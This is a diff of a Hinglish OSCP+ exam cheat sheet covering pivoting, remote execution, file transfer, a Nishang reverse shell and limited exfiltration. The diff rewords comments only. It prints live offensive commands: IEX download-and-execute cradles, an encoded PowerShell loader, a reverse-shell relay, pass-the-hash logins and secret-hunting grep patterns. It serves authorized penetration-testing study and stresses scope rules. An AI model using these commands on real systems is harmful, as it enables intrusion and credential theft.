 ssh -N -f -o ExitOnForwardFailure=yes -o ServerAliveInterval=60 -L 8080:$INTERNAL_IP:80 "$AUTH_USER@$PIVOT"
@@ -335,26 +335,26 @@ ssh -N -f -o ExitOnForwardFailure=yes -o ServerAliveInterval=60 -L 8080:$INTERNA
 <summary>🔌 14.7 Socat &amp; Quick Methods</summary>
 <p><code>[PIVOT:SOCAT]</code></p>
 <pre class="ref-code"><code class="language-bash"># ── SOCAT PORT FORWARD ──
-# bind=127.0.0.1 listener ko baaki har interface se door rakhta hai; PID record karo.
+# bind=127.0.0.1 rakhne se listener baaki interfaces par nahi khulta; PID note kar lo.
 socat TCP-LISTEN:8080,bind=127.0.0.1,fork TCP:$INTERNAL_IP:80 &amp;
 echo $! &gt; /tmp/socat-8080.pid
-# Rev-shell relay — listener port aur forward port Kali listener se MATCH karne chahiye:
+# Reverse-shell relay — listener port aur forward port Kali wale listener se match hone chahiye:
 # Kali listener PEHLE: nc -lvnp $LPORT
 socat TCP-LISTEN:4444,bind=127.0.0.1,fork TCP:$LHOST:$LPORT &amp;
 echo $! &gt; /tmp/socat.pid
 # Rollback: kill $(cat /tmp/socat.pid) $(cat /tmp/socat-8080.pid)
 
 # ── PLINK (Windows, GUI-less PuTTY) ──
-# plink.exe pehle Windows pivot par transfer karo (§15.2) aur uska hash verify karo.
-# Key auth use karo (-i key.ppk) — command line par kabhi -pw nahi (password
-# process list / history me chala jata hai). Host key pehle EK BAAR interactively accept karo
-# (plink -ssh $LHOST), phir baad ke runs ke liye -batch use karo.
+# plink.exe pehle Windows pivot par bhejo (§15.2) aur uska hash check karo.
+# Key auth use karo (-i key.ppk) — command line par -pw kabhi mat do (password
+# process list aur history me dikh jata hai). Host key pehle ek baar khud accept karo
+# (plink -ssh $LHOST), phir aage ke runs me -batch use karo.
 plink.exe -ssh -i key.ppk -l "$AUTH_USER" -batch -R 4444:127.0.0.1:4444 $LHOST
 plink.exe -ssh -i key.ppk -l "$AUTH_USER" -batch -D 1080 $LHOST              # SOCKS
 
-# ── NETCAT RELAY (AAKHRI RAASTA — socat/Chisel prefer karo) ──
-# Flavour note: ye file `nc -nvlp` par standardise karti hai (OpenBSD nc -l ke saath -p reject karta hai;
-# Nmap ncat iske badle `ncat -l -p 8080` use karta hai). Pehle `nc -h` check karo.
+# ── NETCAT RELAY (AAKHRI RAASTA — pehle socat/Chisel try karo) ──
+# Note: is file me `nc -nvlp` hi use hota hai (OpenBSD wala nc -l ke saath -p nahi leta;
+# Nmap ka ncat iski jagah `ncat -l -p 8080` use karta hai). Pehle `nc -h` check karo.
 mkfifo /tmp/pipe
 timeout 300 bash -c 'nc -nvlp 8080 &lt; /tmp/pipe | nc $INTERNAL_IP 80 &gt; /tmp/pipe' &amp;
 echo $! &gt; /tmp/nc-relay.pid
@@ -364,54 +364,54 @@ echo $! &gt; /tmp/nc-relay.pid
 <details id="ref-14-6-remote-execution-methods-post-compromise">
 <summary>🖥️ 14.8 Remote Execution Methods (Compromise Ke Baad)</summary>
 <pre class="ref-code"><code class="language-bash"># Variables: $DOMAIN / $AUTH_USER / $TARGET / $NTLMHASH §14.0 aur
-# credential ledger se. $TARGET woh host hai jiske against execute karoge; jahan
-# Kerberos/DC resolution involved ho wahan `-dc-ip $DC_IP` add karo.
+# credential ledger se. $TARGET wo host hai jis par command chalegi; jahan
+# Kerberos ya DC resolution ka kaam ho, wahan `-dc-ip $DC_IP` add karo.
 # ── SMB EXECUTION ──
 impacket-psexec "$DOMAIN/$AUTH_USER@$TARGET"     # service banata hai, SYSTEM deta hai
 impacket-psexec "$DOMAIN/$AUTH_USER@$TARGET" -hashes ":$NTLMHASH"
-# Cleanup: psexec ek (random-named) service chhodta hai — uska naam output se
-# record karo, phir: sc query &lt;service&gt; ; sc delete &lt;service&gt;  (aur dropped binary bhi hatao)
+# Cleanup: psexec ek random naam wali service chhod deta hai — uska naam output se
+# record karo, phir: sc query &lt;service&gt; ; sc delete &lt;service&gt;  (aur jo binary gira tha, use bhi hatao)
 
 # ── WMI EXECUTION ──
-impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET"    # koi service nahi banti — aam taur par kam noisy (apne environment me verify karo)
+impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET"    # koi service nahi banti — aam taur par kam shor hota hai (apne environment me check kar lo)
 impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET" -hashes ":$NTLMHASH"
 
-# ── SMB SERVICE (psexec se quieter) ──
-impacket-smbexec "$DOMAIN/$AUTH_USER@$TARGET"    # disk par koi binary nahi girti (aam taur par kam noisy — apne environment me verify karo)
+# ── SMB SERVICE (psexec se kam shor wala) ──
+impacket-smbexec "$DOMAIN/$AUTH_USER@$TARGET"    # disk par koi binary nahi girti (aam taur par kam shor hota hai — apne environment me check kar lo)
 
 # ── WINRM ──
 evil-winrm -i $TARGET -u "$AUTH_USER" -p "$AUTH_PASS"
 evil-winrm -i $TARGET -u "$AUTH_USER" -H "$NTLMHASH"    # PtH
 
 # ── RDP ──
-# PEHLE /cert-ignore ke BINA try karo; sirf tab add karo jab cert hi diagnosed problem ho.
+# Pehle /cert-ignore ke bina try karo; ye tabhi add karo jab pakka ho ki problem cert ki hi hai.
 xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$TARGET +clipboard /dynamic-resolution
-# RDP par PtH sirf tab kaam karta hai jab target par RestrictedAdmin enabled ho — pehle check karo:
+# RDP par PtH tabhi kaam karega jab target par RestrictedAdmin on ho — pehle check kar lo:
 #   reg query "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin
-#   (0 = RestrictedAdmin enabled; 1/absent = RDP par PtH generic error se fail hoga)
+#   (0 = RestrictedAdmin on hai; 1 ya value hi na ho = RDP par PtH aam se error ke saath fail hoga)
 xfreerdp /u:Administrator /pth:"$NTLMHASH" /v:$TARGET  # PtH (RestrictedAdmin mode)
 
 # ── nxc TARGETED VALIDATION ──
-# Naya material milne ke baad scan/graph se ek justified host/service se shuru karo.
+# Naya kuch mile to scan ya graph dekh kar ek justified host/service se shuru karo.
 nxc smb $TARGET -u Administrator -H "$NTLMHASH"
 # --local-auth ke bina nxc DOMAIN auth try karta hai; --local-auth ke SAATH woh SAM/local
-# auth try karta hai — hash kahan se aaya us hisab se chuno (domain/DCSync vs local SAM dump):
+# auth try karta hai — hash kahan se aaya hai, usi hisab se chuno (domain/DCSync ya local SAM dump):
 nxc smb $TARGET -u Administrator -H "$NTLMHASH" --local-auth
-# Credential Debt / observed services ko agla host decide karne do; subnet ko blanket mat karo.
+# Agla host Credential Debt aur jo services dikhi hain, unse chuno; poore subnet par andha-dhundh mat chalao.
 </code></pre>
 </details>
 <hr/>
 <h2 id="ref-15-file-transfers-every-method">15. FILE TRANSFERS --- HAR METHOD</h2>
 <details id="ref-15-1-serving-files-from-kali">
 <summary>🌐 15.1 Kali Se Files Serve Karna</summary>
-<pre class="ref-code"><code class="language-bash"># HTTP (sabse reliable) — $LHOST par bind karo, EK directory serve karo, 8000/8080 prefer karo
-# (port 80 ko root chahiye aur woh pehle se use me ho sakta hai):
+<pre class="ref-code"><code class="language-bash"># HTTP (sabse reliable) — $LHOST par bind karo, sirf ek directory serve karo, port 8000 ya 8080 rakho
+# (port 80 ke liye root chahiye aur wo pehle se use me ho sakta hai):
 python3 -m http.server 8080 --bind "$LHOST" --directory /path/to/share
 ss -lntp | grep 8080 || echo "HTTP SERVER NOT LISTENING — check the port/directory"
-# Har file ka hash serve karne se PEHLE verify karo: sha256sum /path/to/share/*
+# Har file ka hash serve karne se pehle check karo: sha256sum /path/to/share/*
 
-# HTTPS (agar target ko SSL chahiye) — ssl.wrap_socket Python 3.12 me hata diya gaya,
-# isliye SSLContext use karo; cert ko SAN chahiye warna modern clients reject karte hain:
+# HTTPS (agar target ko SSL chahiye) — ssl.wrap_socket Python 3.12 me hat gaya hai,
+# isliye SSLContext use karo; cert me SAN hona chahiye, warna aaj ke clients use reject kar denge:
 openssl req -new -x509 -keyout /tmp/server.pem -out /tmp/server.pem -days 1 -nodes \
   -subj "/CN=$LHOST" -addext "subjectAltName=IP:$LHOST" 2&gt;/dev/null
 chmod 600 /tmp/server.pem
@@ -422,28 +422,28 @@ ctx.load_cert_chain('/tmp/server.pem')
 httpd = http.server.HTTPServer(('$LHOST', 8443), http.server.SimpleHTTPRequestHandler)
 httpd.socket = ctx.wrap_socket(httpd.socket, server_side=True)
 httpd.serve_forever()"
-# Apne server ke against client side: curl -k https://$LHOST:8443/file
+# Apne server ko client ki taraf se test karo: curl -k https://$LHOST:8443/file
 # (ya curl --cacert /tmp/server.pem agar tumne cert target par copy kiya)
 
 # SMB (Windows ke liye best — PowerShell nahi chahiye):
-# EK dedicated directory share karo, kabhi $(pwd) nahi (tumhara home/notes readable ho jata hai).
-# Port 445 Kali par free hona chahiye. Per-exam random password use karo, kali/kali nahi.
+# Sirf ek alag directory share karo, kabhi $(pwd) nahi (tumhara home aur notes sabko padhne ko mil jayenge).
+# Port 445 Kali par free hona chahiye. Har exam ke liye random password rakho, kali/kali mat rakho.
 mkdir -p /tmp/share
 SMB_PASS=$(openssl rand -hex 8); echo "SMB password (record it — the client login needs it): $SMB_PASS"
 impacket-smbserver share /tmp/share -smb2support -username kali -password "$SMB_PASS"
 # Transfer ho jaye to Ctrl-C se band karo; server ka koi daemon mode nahi hai.
 
 # FTP (purane Windows ke liye):
-# pyftpdlib standard library me NAHI hai — exam se pehle install karo:
+# pyftpdlib Python ke saath pehle se nahi aata — exam se pehle install kar lo:
 #   pip install pyftpdlib
-# -w (anonymous write) tab tak use mat karo jab tak write sach me na chahiye ho, aur tab
-# use scope karo. Non-root port prefer karo (21 ko root chahiye):
+# -w (anonymous write) tabhi use karo jab write sach me chahiye ho, aur tab bhi
+# use limited rakho. Root wala port mat lo (21 ke liye root chahiye):
 python3 -m pyftpdlib -p 2121
 
-# Upload receiver (target SE files pakdo) — koi auth nahi: $LHOST par bind karo aur
-# transfer ke turant baad band karo; baad me upload directory check karo.
+# Upload receiver (target se file lo) — isme koi auth nahi hai: $LHOST par bind karo aur
+# transfer hote hi band kar do; phir upload directory check karo.
 python3 -m uploadserver 8080 --bind "$LHOST"
-# Target uses (sirf ek named, justified file — §15.4, minimum-necessary rule dekho):
+# Target par sirf ek naam wali, justified file ke liye use karo — §15.4 ka minimum-necessary rule dekho:
 #   curl -F 'files=@/tmp/necessary-output.txt' http://$LHOST:8080/upload
 </code></pre>
 </details>
@@ -451,23 +451,23 @@ python3 -m uploadserver 8080 --bind "$LHOST"
 <summary>▣ 15.2 Windows Par Download --- Har Method</summary>
 <p><code>[TRANSFER:WINDOWS]</code></p>
 <pre class="ref-code"><code class="language-powershell"># ── POWERSHELL (sabse reliable) ──
-# HAR METHOD KE BAAD VERIFY KARO: Kali par pehle `sha256sum file.exe` chalao aur
+# HAR METHOD KE BAAD HASH CHECK KARO: Kali par pehle `sha256sum file.exe` chalao aur
 # hash record karo; target par `Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256` chalao
-# aur compare karo. Truncated ya AV-mangled download kabhi bina check execute mat karo.
+# aur milao. Adhoori ya AV se bigdi hui file bina check kiye kabhi mat chalao.
 # Method 1: WebClient
 (New-Object System.Net.WebClient).DownloadFile("http://$LHOST/file.exe","C:\Users\Public\file.exe")
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
 # Method 2: iwr
 iwr -Uri "http://$LHOST/file.exe" -OutFile "C:\Users\Public\file.exe" -UseBasicParsing
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
-# Method 3: In-memory (DISK WRITE NAHI) — is file ka sabse risky transfer:
-# script ka hash Kali par PEHLE verify karo; warna IEX unverified remote code chalata hai.
+# Method 3: In-memory (disk par kuch nahi likhta) — is file ka sabse risky transfer:
+# script ka hash Kali par pehle check karo; warna IEX bina check kiya remote code chala dega.
 IEX(New-Object Net.WebClient).DownloadString("http://$LHOST/script.ps1")
-# Method 4: Encoded download+exec — EK self-contained block: teeno lines
-# EK PowerShell session me paste karo; $c is block me set hota hai, isliye fresh shell me
-# dobara chalane se value nahi khoti (purana form pehle step me set $c use karta tha,
-# aur yahan bare placeholder tha). -enc line usi session se chalao
-# jisne $c/$b64 set kiya — cmd se $b64 exist hi nahi karta.
+# Method 4: Encoded download+exec — ek hi block hai: teeno line
+# ek hi PowerShell session me paste karo; $c is block me set hota hai, isliye naye shell me
+# dobara chalao to bhi value nahi khoegi (purane tareeke me pehle step wala $c use hota tha,
+# aur yahan sirf placeholder tha). -enc wali line usi session se chalao
+# jisme $c/$b64 set kiya tha — cmd me $b64 hota hi nahi.
 $c = "IEX (New-Object Net.WebClient).DownloadString('http://$LHOST/script.ps1')"
 $b64 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($c))
 powershell -enc $b64
@@ -477,97 +477,97 @@ powershell -enc $b64
 certutil.exe -urlcache -split -f "http://$LHOST/file.exe" C:\Users\Public\file.exe
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
 certutil.exe -urlcache -delete
-# BITS — Start-BitsTransfer prefer karo (bitsadmin deprecated hai); unique job name:
+# BITS — Start-BitsTransfer use karo (bitsadmin purana ho gaya hai); job ka naam har baar alag rakho:
 Start-BitsTransfer -Source "http://$LHOST/file.exe" -Destination "C:\Users\Public\file.exe"
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
 # curl (Win10+):
 curl.exe http://$LHOST/file.exe -o C:\Users\Public\file.exe
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
-# SMB se — §15.1 SMB server PEHLE start karo, phir copy karo:
+# SMB se lena hai to §15.1 wala SMB server pehle start karo, phir copy karo:
 copy \\$LHOST\share\file.exe C:\Users\Public\file.exe
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
 
 # ── BASE64 (network nahi chahiye) ──
-# SIZE GATE: sirf ~200 KB se chhoti files ke liye — Kali par pehle `wc -c file.exe` check karo.
-# Multi-MB binary multi-MB paste ban jata hai jo PowerShell/command-line
-# limits se bada hota hai aur chup-chaap truncate ho jata hai. Likhne ke baad length + hash verify karo.
+# SIZE KA DHYAAN: sirf ~200 KB se chhoti file ke liye — Kali par pehle `wc -c file.exe` check karo.
+# Kai MB ki binary kai MB ka paste ban jayegi, jo PowerShell ya command-line ki
+# limit se badi hogi aur bina bataye kat jayegi. File likhne ke baad length aur hash dono check karo.
 # Attacker:
 wc -c file.exe
 base64 -w 0 file.exe; echo
 # Target (PowerShell):
 $b = "PASTE_BASE64_HERE"
-$b.Length   # Kali-side base64 length ke against sanity check
+$b.Length   # Kali wali base64 length se milakar check karo
 [IO.File]::WriteAllBytes("C:\Users\Public\file.exe",[Convert]::FromBase64String($b))
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
 </code></pre>
 </details>
 <details id="ref-15-2a-nishang-secondary">
 <summary>🪟 15.2A Nishang — Secondary PowerShell Shell Toolkit (Fallback)</summary>
-<p><strong>Kab use karo:</strong> jab tumhare paas authorized Windows PowerShell execution ho aur tumhare aam built-in PowerShell / file-transfer aur shell options kaam na kar rahe hon. <strong>Ye iska badal nahi hai:</strong> basic Windows enumeration, manual privilege escalation, NetExec, ya Impacket ke liye. Source: <a data-pre-exam-only href="https://github.com/samratashok/nishang" target="_blank" rel="noopener noreferrer">samratashok/nishang ↗</a> (pinned commit <code>d87229d2</code>, 2 Dec 2026 ko verified).</p>
-<p><strong>Exam guardrail:</strong> Nishang scripts ka ek collection hai, koi blanket-approved exam technique nahi. Current OffSec exam guide aur har script ka behavior check karo. Persistence, unrestricted automated exploitation, mass-scanning aur doosri prohibited functionality se bacho. Sirf zaroori module hi in-scope target par use karo.</p>
+<p><strong>Kab use karo:</strong> jab Windows par PowerShell chalane ki permission ho aur aam built-in PowerShell, file-transfer aur shell wale tareeke kaam na kar rahe hon. <strong>Ye inka badal nahi hai:</strong> basic Windows enumeration, manual privilege escalation, NetExec ya Impacket. Source: <a data-pre-exam-only href="https://github.com/samratashok/nishang" target="_blank" rel="noopener noreferrer">samratashok/nishang ↗</a> (pinned commit <code>d87229d2</code>, 2 Dec 2026 ko check kiya gaya).</p>
+<p><strong>Exam guardrail:</strong> Nishang scripts ka collection hai, exam ke liye blanket approval wali technique nahi hai. Current OffSec exam guide dekho aur har script kya karta hai, ye pehle samjho. Persistence, bina rok-tok automated exploitation, mass-scanning aur dusri mana ki gayi cheezon se bacho. Sirf wahi module use karo jo zaroori ho, aur sirf in-scope target par.</p>
 <p><code>[WINDOWS:SHELL:NISHANG]</code> · <code>[TRANSFER:NISHANG]</code> · <code>[SHELL:POWERSHELL:FALLBACK]</code></p>
-<pre class="ref-code"><code class="language-bash"># Kali: exam se pehle clone karo (exam ke dauraan Internet par depend mat karo).
-# Pinned 2 Dec 2026 (github.com ke against verified): commit
+<pre class="ref-code"><code class="language-bash"># Kali: exam se pehle clone karo (exam ke time Internet ke bharose mat raho).
+# 2 Dec 2026 ko pin kiya gaya (github.com par check karke): commit
 # d87229d2112456470ad30a50edbf312463f2b09a (HEAD, 2 Feb 2023, "Update README.md").
 git clone https://github.com/samratashok/nishang.git
 cd nishang
-git checkout d87229d2112456470ad30a50edbf312463f2b09a   # pinned hai — main ko track mat karo
-git rev-parse HEAD   # d87229d2... print hona chahiye; na ho to ruko — checkout hil gaya
+git checkout d87229d2112456470ad30a50edbf312463f2b09a   # ye pin kiya hua hai — main branch ke peeche mat jao
+git rev-parse HEAD   # d87229d2... print hona chahiye; na aaye to ruko — checkout badal gaya hai
 # Reverse-shell source Shells/Invoke-PowerShellTcp.ps1 me hai
 grep -n 'function Invoke-PowerShellTcp' Shells/Invoke-PowerShellTcp.ps1
-# Sirf wahi serve karo jo in-scope Windows target ke liye zaroori hai:
+# Sirf wahi file serve karo jo in-scope Windows target ke liye zaroori hai:
 cd Shells
-sha256sum Invoke-PowerShellTcp.ps1   # 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868 hona chahiye (pinned commit, 2 Dec 2026 verified)
+sha256sum Invoke-PowerShellTcp.ps1   # 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868 hona chahiye (pinned commit, 2 Dec 2026 ko check kiya gaya)
 python3 -m http.server 8000 --bind "$LHOST"
-# Alag Kali terminal (allowed shell handler chuno):
-# Listener port = invoke port = $LPORT (yahan 4444) — invoke karne se PEHLE prove karo:
+# Dusre Kali terminal me allowed shell handler chalao:
+# Listener port = invoke port = $LPORT (yahan 4444) — invoke karne se pehle test kar lo ki listener chal raha hai:
 rlwrap nc -lvnp $LPORT
 ss -lntp | grep ":$LPORT" || echo "LISTENER NOT UP — do not invoke on the target yet"
 </code></pre>
-<pre class="ref-code"><code class="language-powershell"># Authorized PowerShell execution wale Windows target par:
-# PEHLE disk par download karo taaki hash check ho sake — unverified remote script
-# IEX mat karo (plain-HTTP IEX is file ka sabse risky transfer hai).
+<pre class="ref-code"><code class="language-powershell"># Jis Windows target par PowerShell chalane ki permission hai, wahan:
+# Pehle disk par download karo, taaki hash check ho sake — bina check ki remote script ko
+# IEX mat karo (plain HTTP par IEX is file ka sabse risky transfer hai).
 # Expected SHA-256 (pinned commit, 2 Dec 2026 verified):
 # 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868
 (New-Object System.Net.WebClient).DownloadFile('http://$LHOST:8000/Invoke-PowerShellTcp.ps1','C:\Users\Public\Invoke-PowerShellTcp.ps1')
-Get-FileHash C:\Users\Public\Invoke-PowerShellTcp.ps1 -Algorithm SHA256   # upar wale hash se match hona chahiye; na ho to ruko
+Get-FileHash C:\Users\Public\Invoke-PowerShellTcp.ps1 -Algorithm SHA256   # upar wale hash se match hona chahiye; match na ho to ruko
 . C:\Users\Public\Invoke-PowerShellTcp.ps1
-# Explicitly invoke karo; sirf import karne se shell nahi banta.
-# Listener port = invoke port = $LPORT — listener pehle se proved up hona chahiye (upar dekho).
+# Script ko saaf taur par invoke karo; sirf import karne se shell nahi milega.
+# Listener port = invoke port = $LPORT — listener pehle se chalta hua test kar lena chahiye (upar dekho).
 Invoke-PowerShellTcp -Reverse -IPAddress $LHOST -Port $LPORT
 </code></pre>
-<p><strong>Failure checks:</strong> $LHOST ko apne reachable Kali/tunnel address par set karo; listener port tak egress, Windows PowerShell ki availability, aur kya host protections ne script execution block kiya — ye sab confirm karo. Jab aam built-in PowerShell / WinRM / SMB route kaam kare to usi ko pehle rakho; default me security controls disable mat karo.</p>
+<p><strong>Failure checks:</strong> $LHOST ko us Kali/tunnel address par set karo jahan target pahunch sake; listener port tak bahar jaane ka raasta hai ya nahi, Windows PowerShell mil raha hai ya nahi, aur host protection ne script roki to nahi — ye sab check karo. Jab aam built-in PowerShell, WinRM ya SMB wala raasta kaam kare, to pehle wahi rakho; bina wajah security controls band mat karo.</p>
 </details>
 
 <details id="ref-15-3-download-on-linux-every-method">
 <summary>🐧 15.3 Linux Par Download --- Har Method</summary>
 <p><code>[TRANSFER:LINUX]</code></p>
-<pre class="ref-code"><code class="language-bash"># HAR METHOD KE BAAD VERIFY KARO: Kali par pehle `sha256sum file` chalao aur
-# hash record karo; target par `sha256sum /tmp/file` chalao aur execute karne se pehle compare karo.
+<pre class="ref-code"><code class="language-bash"># HAR METHOD KE BAAD HASH CHECK KARO: Kali par pehle `sha256sum file` chalao aur
+# hash note kar lo; target par `sha256sum /tmp/file` chalao aur chalane se pehle milao.
 wget http://$LHOST/file -O /tmp/file
 curl http://$LHOST/file -o /tmp/file
-# curl -sk use mat karo (ye HTTPS ki ekmatra integrity check band kar deta hai).
-# Sirf apne §15.1 server ke against, aur baad me hash check ke saath:
+# curl -sk use mat karo (is se HTTPS ki ek hi integrity check band ho jati hai).
+# Sirf apne §15.1 wale server se lo, aur baad me hash zaroor check karo:
 #   curl -k https://$LHOST:8443/file -o /tmp/file
 sha256sum /tmp/file
 
-# /dev/tcp (bash built-in — tools nahi chahiye!):
-# Header-aware strip: pehli blank line par kaato, fixed header count kabhi assume mat karo
-# (purana `tail -n +7` binary ko kharab kar deta hai jab bhi server extra headers bhejta hai).
+# /dev/tcp (bash me pehle se hai — koi tool nahi chahiye!):
+# Header dekh kar kaato: pehli blank line par kaato, header ki ginti fix mat maano
+# (purana `tail -n +7` wala tareeka server ke extra header bhejne par binary kharab kar deta hai).
 exec 3&lt;&gt;/dev/tcp/$LHOST/8080
 printf "GET /file HTTP/1.0\r\nHost: $LHOST\r\n\r\n" &gt;&amp;3
 awk 'BEGIN{f=0} /^\r?$/{if(!f){f=1;next}} f{print}' &lt;&amp;3 &gt; /tmp/file
 exec 3&gt;&amp;-
 sha256sum /tmp/file
 
-# Python (urlretrieve Python 3.13 me hata diya gaya — urlopen use karo):
+# Python (Python 3.13 me urlretrieve hat gaya hai — urlopen use karo):
 python3 -c "import urllib.request; open('/tmp/file','wb').write(urllib.request.urlopen('http://$LHOST/file').read())"
 sha256sum /tmp/file
 
 # SCP (agar SSH access hai):
-REMOTE_PATH='<path-on-remote-host>'  # e.g. /home/user/file — pehle ye set karo, neeche wali scp lines ise use karti hain
+REMOTE_PATH='<path-on-remote-host>'  # jaise /home/user/file — pehle ye set karo, neeche wali scp line yahi use karegi
 scp "$USER@$LHOST:$REMOTE_PATH" /tmp/file
-# Key ke saath: key pehle mode 600 honi chahiye:
+# Key use kar rahe ho to uska mode pehle 600 kar lo:
 chmod 600 key
 scp -i key "$USER@$LHOST:$REMOTE_PATH" /tmp/file
 sha256sum /tmp/file
@@ -575,37 +575,37 @@ sha256sum /tmp/file
 </details>
 <details id="ref-15-4-exfiltration-get-files-back-to-kali">
 <summary>📤 15.4 Zaroori File Lena --- RULE-SENSITIVE</summary>
-<div class="privacy" style="margin:10px 0"><strong>Current OSCP+ rule:</strong> exam environment se applications, files, ya source code apni local machine par download mat karo, jab tak woh file target ko compromise karne ke liye zaroori na ho. Objective poora hone ke baad local copy delete kar do. Pehle file ko wahin padhna/search karna prefer karo.</div>
-<pre class="ref-code"><code class="language-bash"># 1) PEHLE: jab bhi mumkin ho remotely/in-place inspect karo
-sed -n '1,160p' <config-path-on-target>  # recon ke asli path se badlo — literal /path/to/* kabhi paste mat karo
+<div class="privacy" style="margin:10px 0"><strong>Current OSCP+ rule:</strong> exam environment se koi application, file ya source code apni machine par mat lao, jab tak wo file target ko compromise karne ke liye zaroori na ho. Kaam ho jaye to local copy delete kar do. Pehle koshish karo ki file wahin padh lo ya wahin search kar lo.</div>
+<pre class="ref-code"><code class="language-bash"># 1) PEHLE: ho sake to file ko wahin, target par hi dekho
+sed -n '1,160p' <config-path-on-target>  # recon me mile asli path se badlo — /path/to/* jaisa placeholder kabhi paste mat karo
 grep -RniE 'pass|secret|token|key|jdbc|connection' <app-path-on-target> 2&gt;/dev/null
 
-# 2) SIRF TAB JAB EXACT FILE COMPROMISE KE LIYE ZAROORI HO:
-# Transfer se PEHLE TARGET-side hash record karo, phir baad me compare karo — bina
-# reference value wala hash kuch prove nahi karta:
+# 2) SIRF TAB, JAB WAHI FILE COMPROMISE KE LIYE ZAROORI HO:
+# Transfer se pehle target par hash note kar lo, phir baad me milao — pehle ki
+# value na ho to hash kuch prove nahi karta:
 #   target par: sha256sum /absolute/path/to/NECESSARY_FILE   (Linux)
 #   target par: Get-FileHash C:\absolute\path\NECESSARY_FILE -Algorithm SHA256   (Windows)
-# Kali -&gt; EK justified Linux file retrieve karo
+# Kali par sirf ek justified Linux file lao
 mkdir -p loot/necessary
 scp "$USER@$TARGET:/absolute/path/to/NECESSARY_FILE" loot/necessary/
-sha256sum loot/necessary/NECESSARY_FILE   # upar record kiye target-side hash se match hona chahiye
+sha256sum loot/necessary/NECESSARY_FILE   # upar note kiye hue target wale hash se match hona chahiye
 
-# Windows / Evil-WinRM -&gt; EK justified file retrieve karo
-# (local path forward slashes use karta hai — backslashes Kali par fail hote hain ya galat jagah girte hain):
+# Windows / Evil-WinRM se sirf ek justified file lao
+# (local path me forward slash use karo — backslash Kali par fail hota hai ya file galat jagah chali jati hai):
 download C:\absolute\path\NECESSARY_FILE loot/necessary/NECESSARY_FILE
 
-# Record karo local copy KYUN zaroori thi aur kis target se aayi.
-# Objective poora hone ke baad local exam-environment copy delete karo:
+# Likho ki local copy kyun zaroori thi aur kis target se aayi thi.
+# Kaam ho jane ke baad exam environment se li gayi local copy delete kar do:
 rm -f loot/necessary/NECESSARY_FILE
-ls loot/necessary/   # verify karo copy sach me gayab hai
+ls loot/necessary/   # check karo ki copy sach me gayab hai
 </code></pre>
-<p><strong>Ise collection/exfiltration checklist ki tarah mat use karo.</strong> Recursive home/profile/share downloads, bulk archives, database dumps, ya “sab kuch utha lo, baad me grep karenge” wale behavior se bacho. Sirf minimum exact artifact lo, woh bhi tab jab woh compromise ke liye zaroori ho.</p>
+<p><strong>Ise sab kuch ikattha karne wali checklist mat samjho.</strong> Poora home, profile ya share download karna, bade archive ya database dump uthana, ya “sab utha lo, baad me grep karenge” — in sab se bacho. Sirf utni hi file lo jitni zaroori hai, wo bhi tab jab compromise ke liye sach me chahiye ho.</p>
 </details>
 <hr/>
-<h2 id="ref-16-execution-constraints-defensive-friction">16. EXECUTION CONSTRAINTS &amp; DEFENSIVE FRICTION (rukawatein aur defensive adchan)</h2>
-<p><strong>Goal:</strong> pata karo ki <em>kyon</em> ek sahi action fail hua, phir sabse chhota compatible path chuno. “Disable Defender / bypass AMSI” ko default hypothesis mat banao. Agar tumhare paas pehle se Administrator/SYSTEM hai, to host ki security state badalne se pehle evidence bank kar lo.</p>
+<h2 id="ref-16-execution-constraints-defensive-friction">16. EXECUTION CONSTRAINTS &amp; DEFENSIVE FRICTION (rukawatein aur defensive rok-tok)</h2>
+<p><strong>Goal:</strong> pehle pata karo ki sahi lagne wala action fail <em>kyun</em> hua, phir sabse chhota compatible raasta chuno. “Disable Defender / bypass AMSI” ko pehli soch mat banao. Agar Administrator/SYSTEM pehle se mil gaya hai, to host ki security state badalne se pehle evidence save kar lo.</p>
 <details id="ref-16-1-disable-bypass-windows-defender">
-<summary>🧭 16.1 Kuch Bhi Badalne Se Pehle Rukawat Ko Diagnose Karo</summary>
+<summary>🧭 16.1 Kuch Bhi Badalne Se Pehle Samjho Rukawat Kya Hai</summary>
 <pre class="ref-code"><code class="language-powershell"># Identity / architecture / PowerShell mode
 whoami /all
 [Environment]::Is64BitProcess
@@ -613,11 +613,11 @@ $PSVersionTable
 $ExecutionContext.SessionState.LanguageMode
 Get-ExecutionPolicy -List
 
-# Defensive state — SIRF READ KARO
+# Defensive state — SIRF PADHO, BADLO MAT
 Get-MpComputerStatus | Select-Object AMServiceEnabled,AntivirusEnabled,RealTimeProtectionEnabled,BehaviorMonitorEnabled
 Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections   # admin chahiye — error aaye to skip karo aur iske badle whoami /priv + $ExecutionContext.SessionState.LanguageMode use karo
 
-# Milne wale interpreters / transfer helpers
+# Kaun se interpreter / transfer helper mil sakte hain
 where.exe powershell
 where.exe pwsh
 where.exe cmd
@@ -625,49 +625,49 @@ where.exe certutil
 where.exe curl
 where.exe bitsadmin
 Get-Command powershell,pwsh,cmd,certutil,curl -ErrorAction SilentlyContinue</code></pre>
-<p><strong>Pehle classify karo:</strong> execution policy, Constrained Language/AppLocker/WDAC, AMSI/Defender detection, galat architecture, filesystem ACL, missing interpreter, transfer failure, ya bas ek galat command. Exact error text sambhal kar rakho.</p>
